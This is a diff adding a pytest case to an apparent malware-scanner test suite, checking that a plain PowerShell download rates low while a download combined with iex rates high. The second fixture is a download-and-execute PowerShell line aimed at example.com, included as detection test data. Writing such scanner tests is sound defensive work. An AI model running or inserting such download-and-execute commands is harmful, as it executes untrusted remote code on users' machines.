@@ -61,6 +61,15 @@ def test_harmless_script(tmp_path):
     assert engine().scan_file(f) == []
 
 
+def test_weak_script_tricks_are_low_until_combined(tmp_path):
+    a = tmp_path / "a.ps1"
+    a.write_text("Invoke-WebRequest https://example.com/x.zip -OutFile x.zip")
+    assert engine().scan_file(a)[0].severity == "low"
+    b = tmp_path / "b.ps1"
+    b.write_text("iwr https://example.com/x.ps1 | out-file x.ps1\niex($s)")
+    assert engine().scan_file(b)[0].severity == "high"
+
+
 def test_hash_db(tmp_path):
     f = tmp_path / "bad.bin"
     f.write_bytes(b"pretend malware")
